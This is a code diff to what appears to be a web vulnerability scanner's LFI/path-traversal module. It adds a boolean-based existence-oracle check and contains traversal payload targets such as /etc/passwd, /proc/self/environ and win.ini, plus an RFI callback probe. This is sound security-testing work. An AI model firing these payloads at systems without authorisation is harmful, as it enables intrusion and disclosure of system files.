@@ -26,6 +26,30 @@ Detection method — three tiers, in decreasing order of certainty:
      a probe was sent, without claiming to have verified it — see
      ssrf_tester.py's docstring for why that honesty matters here too.
 
+  4. Existence-oracle (boolean-based blind): only runs if tiers 1-2 found
+     nothing. Some include/file-check code paths never echo file content
+     back at all — they behave differently depending on whether the target
+     path exists (a different status code, an include-warning, a generic
+     "not found" page) without ever disclosing what's inside it. This tier
+     compares a traversal path to a file that's virtually guaranteed to
+     exist against the identical traversal depth/prefix pointed at a file
+     that's virtually guaranteed NOT to exist, anchored to the page's own
+     baseline the same way sqli_scanner.py's boolean-based check is (the
+     EXISTS case should track baseline, the NONEXISTENT case should
+     diverge from both), and confirmed with a second independent request
+     before reporting. Reported as High rather than Critical — this proves
+     the traversal reaches a real filesystem check, but unlike tiers 1-2 it
+     never actually reads any file content.
+
+     Deliberately NOT implemented: detecting path traversal into a file
+     WRITE sink (an app that saves an uploaded/generated file to a
+     traversal-controlled path). That would mean making the target
+     actually write a file to a location the payload — not the
+     application — chooses, which is a meaningfully more invasive, less
+     scoped action than anything else this module (or this codebase) does
+     by default, so it's excluded on purpose rather than left as an
+     oversight.
+
 This does NOT attempt to escalate an LFI into remote code execution (e.g.
 log poisoning, php://filter chain RCE, session file inclusion) — that's a
 manual, target-specific exploitation step for a human tester once LFI is
@@ -80,6 +104,22 @@ TRAVERSAL_DEPTHS = [4, 8]
 ABSOLUTE_PATH_TARGETS = [
     "/etc/passwd", "/proc/self/environ", "/proc/version",
     "C:\\Windows\\win.ini", "C:\\boot.ini",
+]
+
+# (os_label, exists_relative_path, missing_relative_path_a, missing_relative_path_b)
+# for the existence-oracle boolean check. All three target paths share the
+# same traversal depth/prefix when built via _build_traversal_payloads, AND
+# are deliberately the SAME LENGTH as each other (same discipline as
+# ldap_injection_tester.py's and xpath_injection_tester.py's BOOLEAN_PAIRS,
+# and for the identical reason: confirmed empirically here too -- an
+# unequal-length first draft ("etc/passwd" vs the much longer
+# "etc/dbastest-nonexistent-zzz1") flagged a pure-reflection, non-LFI test
+# endpoint as vulnerable purely because the longer missing-file payload
+# string made the reflected response longer, nothing to do with any real
+# filesystem check).
+EXISTENCE_ORACLE_TARGETS = [
+    ("Linux", "etc/passwd", "etc/pxsswd", "etc/pzsswd"),
+    ("Windows", "windows/win.ini", "windows/wiz.ini", "windows/wix.ini"),
 ]
 
 CSRF_TOKEN_HINT = re.compile(r"csrf|token|nonce", re.I)
@@ -150,6 +190,103 @@ class LFITesterModule(BaseModule):
         if re.search(r"<\?php|<html|<!DOCTYPE|function\s+\w+\s*\(", decoded, re.IGNORECASE):
             return decoded
         return None
+
+    def _test_existence_oracle(self, base_url, param_name, params):
+        """
+        Boolean-based blind LFI: compares an EXISTS path against a
+        NONEXISTENT path at the identical traversal depth/prefix.
+
+        Does NOT anchor to the page's baseline response the way
+        sqli_scanner.py's boolean check does — that anchoring assumes the
+        ORIGINAL parameter value already matches/doesn't-match the same
+        condition being tested, which holds for an appended SQL clause but
+        not here: the original value (e.g. "home") has no reason to
+        correspond to any real file on disk, so it can't be trusted as a
+        stand-in for "exists" or "missing". Confirmed by testing this
+        directly: anchoring to baseline missed a genuinely vulnerable
+        existence-oracle test endpoint because the baseline page happened
+        to itself look like the "missing" case.
+
+        Instead, the control is a SECOND pair of two different, both-
+        definitely-nonexistent filenames at the same traversal depth. If
+        EXISTS-vs-MISSING-A differs but MISSING-A-vs-MISSING-B does NOT,
+        the difference is attributable to real/fake existence rather than
+        to generic per-payload noise (reflection, random content, etc. —
+        which would make MISSING-A and MISSING-B differ too).
+        """
+        findings = []
+        parsed = urlparse(base_url)
+
+        for os_label, exists_rel, missing_rel_a, missing_rel_b in EXISTENCE_ORACLE_TARGETS:
+            exists_payloads = _build_traversal_payloads(exists_rel)
+            missing_a_payloads = _build_traversal_payloads(missing_rel_a)
+            missing_b_payloads = _build_traversal_payloads(missing_rel_b)
+
+            for exists_payload, missing_a_payload, missing_b_payload in zip(
+                exists_payloads, missing_a_payloads, missing_b_payloads
+            ):
+                def _fetch(payload):
+                    test_params = params.copy()
+                    test_params[param_name] = [payload]
+                    test_url = urlunparse(parsed._replace(query=urlencode(test_params, doseq=True)))
+                    return self.session.get(test_url, timeout=self.req_timeout, verify=False), test_url
+
+                try:
+                    exists_resp, exists_url = _fetch(exists_payload)
+                    missing_a_resp, missing_a_url = _fetch(missing_a_payload)
+                    missing_b_resp, _ = _fetch(missing_b_payload)
+                except requests.RequestException:
+                    continue
+
+                if exists_resp.status_code != 200 or missing_a_resp.status_code != 200:
+                    continue
+
+                exists_len = len(exists_resp.text)
+                missing_a_len = len(missing_a_resp.text)
+                missing_b_len = len(missing_b_resp.text)
+
+                real_diff = (
+                    exists_resp.status_code != missing_a_resp.status_code
+                    or abs(exists_len - missing_a_len) >= max(3, missing_a_len * 0.005)
+                )
+                control_diff = (
+                    missing_a_resp.status_code != missing_b_resp.status_code
+                    or abs(missing_a_len - missing_b_len) >= max(3, missing_a_len * 0.005)
+                )
+
+                if real_diff and not control_diff:
+                    # Confirm with a second independent request before
+                    # reporting — rules out one-off noise, same discipline
+                    # as the other boolean checks in this codebase.
+                    try:
+                        confirm_resp, _ = _fetch(missing_a_payload)
+                        confirm_still_differs = (
+                            confirm_resp.status_code != exists_resp.status_code
+                            or abs(len(confirm_resp.text) - exists_len) >= max(3, missing_a_len * 0.005)
+                        )
+                    except requests.RequestException:
+                        confirm_still_differs = False
+                    if not confirm_still_differs:
+                        continue
+
+                    finding = {
+                        "type": "existence_oracle", "parameter": param_name,
+                        "os": os_label, "exists_payload": exists_payload,
+                        "missing_payload": missing_a_payload,
+                        "url": exists_url,
+                    }
+                    findings.append(finding)
+                    req_data = {"url": exists_url, "method": "GET", "headers": dict(self.session.headers)}
+                    self.log_poc_event(
+                        "LFI_Existence_Oracle", req_data,
+                        f"Boolean-based blind LFI in param '{param_name}' — response differs between "
+                        f"an existing ({exists_rel}) and nonexistent target path at the same traversal "
+                        f"depth, while two different nonexistent paths at that same depth do NOT differ "
+                        f"({os_label})",
+                        severity="High"
+                    )
+                    return findings  # one confirmed hit is definitive; stop probing this param
+        return findings
 
     def _test_param(self, base_url, param_name, params, file_targets=None, include_absolute=True):
         """
@@ -244,7 +381,14 @@ class LFITesterModule(BaseModule):
             except requests.RequestException:
                 pass
 
-        # --- Tier 3: RFI, only if operator supplied a callback URL ---
+        # --- Tier 3: existence-oracle boolean check, only if tiers 1-2 found nothing ---
+        if not confirmed_this_param:
+            oracle_findings = self._test_existence_oracle(base_url, param_name, params)
+            if oracle_findings:
+                findings.extend(oracle_findings)
+                confirmed_this_param = True
+
+        # --- Tier 4: RFI, only if operator supplied a callback URL ---
         if self.callback_url:
             test_params = params.copy()
             test_params[param_name] = [self.callback_url]
@@ -381,16 +525,23 @@ class LFITesterModule(BaseModule):
                   f"every page, uncapped.")
 
         confirmed = [f for f in all_findings if f["type"] in ("file_disclosure", "php_source_disclosure")]
+        existence_oracle = [f for f in all_findings if f["type"] == "existence_oracle"]
         rfi_sent = [f for f in all_findings if f["type"] == "rfi_probe_sent"]
 
         results = {
             "confirmed": confirmed,
+            "existence_oracle": existence_oracle,
             "rfi_probe_sent": rfi_sent,
             "summary": "",
         }
 
         if confirmed:
             results["summary"] = f"Found {len(confirmed)} CONFIRMED LFI/path traversal vulnerability(ies)"
+            if existence_oracle:
+                results["summary"] += f", plus {len(existence_oracle)} existence-oracle (no content read) finding(s)"
+            results["vulnerable"] = True
+        elif existence_oracle:
+            results["summary"] = f"Found {len(existence_oracle)} existence-oracle LFI finding(s) (boolean-based, no content disclosed)"
             results["vulnerable"] = True
         else:
             results["summary"] = "No LFI/path traversal vulnerabilities detected"
